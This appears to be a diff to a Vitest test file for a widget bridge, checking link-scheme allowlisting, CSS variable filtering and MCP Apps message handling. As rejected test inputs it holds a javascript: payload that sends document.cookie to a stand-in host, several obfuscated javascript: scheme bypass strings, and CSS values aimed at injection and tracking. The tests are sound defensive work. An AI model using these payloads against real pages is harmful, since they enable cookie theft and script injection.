@@ -5,7 +5,7 @@
 // straight to window.open()/ui/open-link without checking it, unlike
 // markdown.js's link renderer which already allowlists schemes.
 import { describe, expect, it } from "vitest";
-import { isSafeLinkUrl, isTrustedMessageSource } from "../src/widgets/bridge.js";
+import { applyHostContext, isSafeLinkUrl, isTrustedMessageSource } from "../src/widgets/bridge.js";
 
 describe("isTrustedMessageSource — postMessage origin handling", () => {
   const parent = { name: "real-host-frame" };
@@ -52,5 +52,131 @@ describe("isSafeLinkUrl — openLink scheme allowlist", () => {
     // controls the shape of.
     const maliciousItemUrl = "javascript:fetch('https://evil.test/steal?c='+document.cookie)";
     expect(isSafeLinkUrl(maliciousItemUrl)).toBe(false);
+  });
+
+  it("rejects C0/DEL control-character and whitespace scheme-obfuscation bypasses", () => {
+    expect(isSafeLinkUrl("java\tscript:alert(1)")).toBe(false);
+    expect(isSafeLinkUrl("\u0001javascript:alert(1)")).toBe(false);
+    expect(isSafeLinkUrl("java\nscript:alert(1)")).toBe(false);
+    expect(isSafeLinkUrl("java\rscript:alert(1)")).toBe(false);
+    expect(isSafeLinkUrl("java script:alert(1)")).toBe(false);
+    expect(isSafeLinkUrl("\u007fjavascript:alert(1)")).toBe(false);
+    expect(isSafeLinkUrl("https://example.test/\u0000evil")).toBe(false);
+  });
+});
+
+describe("applyHostContext", () => {
+  function mockDoc() {
+    const props = new Map<string, string>();
+    return {
+      props,
+      doc: {
+        documentElement: {
+          dataset: {} as Record<string, string | undefined>,
+          style: {
+            colorScheme: "",
+            setProperty(name: string, value: string) {
+              props.set(name, value);
+            },
+          },
+        },
+      },
+    };
+  }
+
+  it("applies theme, colorScheme, allowlisted CSS variables, and safeAreaInsets", () => {
+    const { doc, props } = mockDoc();
+    applyHostContext(
+      {
+        theme: "dark",
+        styles: {
+          variables: {
+            "--color-background-primary": "#111218",
+            "--color-accent": "#7c7cf2",
+            "--font-sans": "Inter, sans-serif",
+            "--evil-var": "#000",
+            "--color-text-primary": "red; position:fixed",
+            "--color-border-primary": "url(https://evil.test/track)",
+          },
+        },
+        safeAreaInsets: { top: 12, right: 0, bottom: 24, left: -5 },
+      },
+      doc,
+    );
+
+    expect(doc.documentElement.dataset.theme).toBe("dark");
+    expect(doc.documentElement.style.colorScheme).toBe("dark");
+    expect(props.get("--color-background-primary")).toBe("#111218");
+    expect(props.get("--color-accent")).toBe("#7c7cf2");
+    expect(props.get("--font-sans")).toBe("Inter, sans-serif");
+    expect(props.has("--evil-var")).toBe(false);
+    expect(props.has("--color-text-primary")).toBe(false);
+    expect(props.has("--color-border-primary")).toBe(false);
+    expect(props.get("--u-safe-top")).toBe("12px");
+    expect(props.get("--u-safe-right")).toBe("0px");
+    expect(props.get("--u-safe-bottom")).toBe("24px");
+    expect(props.has("--u-safe-left")).toBe(false);
+  });
+});
+
+describe("sendMessage & sendPrompt — MCP Apps ui/message schema & error handling", () => {
+  it("sends ui/message content as an array per MCP Apps schema and treats { isError: true } as failure", async () => {
+    const fs = await import("node:fs");
+    const urlMod = await import("node:url");
+    const vm = await import("node:vm");
+    const raw = fs.readFileSync(urlMod.fileURLToPath(new URL("../src/widgets/bridge.js", import.meta.url).href), "utf8").replace(/^export\s+/gm, "");
+    const posted: Array<{ jsonrpc: string; id?: number; method?: string; params?: Record<string, unknown> }> = [];
+    const listeners = new Map<string, Array<(ev: unknown) => void>>();
+    const parentWin = {
+      postMessage(msg: { jsonrpc: string; id?: number; method?: string; params?: Record<string, unknown> }) {
+        posted.push(msg);
+        if (msg.method === "ui/message" && msg.id !== undefined) {
+          queueMicrotask(() => {
+            for (const fn of listeners.get("message") ?? []) {
+              fn({ source: parentWin, data: { jsonrpc: "2.0", id: msg.id, result: { isError: true } } });
+            }
+          });
+        }
+      },
+    };
+    const fakeWin: Record<string, unknown> = {
+      parent: parentWin,
+      addEventListener(type: string, fn: (ev: unknown) => void) {
+        listeners.set(type, [...(listeners.get(type) ?? []), fn]);
+      },
+      removeEventListener() {},
+      setTimeout,
+      clearTimeout,
+    };
+    const fakeDoc = {
+      documentElement: { dataset: {}, style: { colorScheme: "", setProperty() {} } },
+      body: { contains: () => false, appendChild() {} },
+      createElement: () => ({ id: "", className: "", textContent: "", setAttribute() {} }),
+      getElementById: () => null,
+    };
+    vm.runInNewContext(raw, {
+      window: fakeWin,
+      document: fakeDoc,
+      setTimeout,
+      clearTimeout,
+      URL,
+      Map,
+      WeakMap,
+      Set,
+      Promise,
+    });
+    const b = (fakeWin.Unicorn as { bridge: { sendPrompt: (btn: unknown, text: string) => Promise<void> } }).bridge;
+    const btn = {
+      dataset: {} as Record<string, string>,
+      disabled: false,
+      textContent: "Discuss this",
+      setAttribute() {},
+      removeAttribute() {},
+    };
+    await b.sendPrompt(btn, "Tell me more");
+    const msgReq = posted.find((m) => m.method === "ui/message");
+    expect(msgReq?.params).toEqual({ role: "user", content: [{ type: "text", text: "Tell me more" }] });
+    expect(btn.textContent).toBe("Failed — retry");
+    expect(btn.disabled).toBe(false);
   });
 });
